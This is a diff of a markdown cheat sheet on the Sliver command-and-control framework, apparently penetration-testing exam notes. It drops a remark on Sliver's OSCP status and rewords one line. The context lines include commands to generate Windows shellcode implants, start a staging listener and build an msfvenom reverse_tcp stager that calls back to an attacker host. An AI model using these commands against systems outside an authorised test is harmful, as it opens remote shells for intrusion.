@@ -1,7 +1,5 @@
 # Sliver
 
-- [ ] Not on the OSCP exam: Sliver is kept out as a safe reading; OffSec names Empire and Covenant as allowed C2 frameworks but does not name Sliver
-
 ## Start the server
 At the pwn-broker prompt: tool install sliver. Then run the server console on Kali:
 sliver-server
@@ -58,7 +56,7 @@ use THE-SESSION-OR-BEACON-ID
 A reusable Windows shellcode profile and a TCP staging listener:
 profiles new --os windows --arch amd64 --mtls <LHOST>:8888 --format shellcode win-shellcode
 stage-listener --url tcp://<LHOST>:8080 --profile win-shellcode --prepend-size
-A Metasploit custom stager for that listener, with no Meterpreter payload:
+An msfvenom custom stager for that listener, with no Meterpreter payload:
 msfvenom -p windows/x64/custom/reverse_tcp LHOST=<LHOST> LPORT=8080 -f raw -o stager.bin
 - [ ] LHOST and LPORT are the staging listener, not the implant's mTLS listener
 - [ ] Sliver's generate stager command is removed; use msfvenom or a custom stager
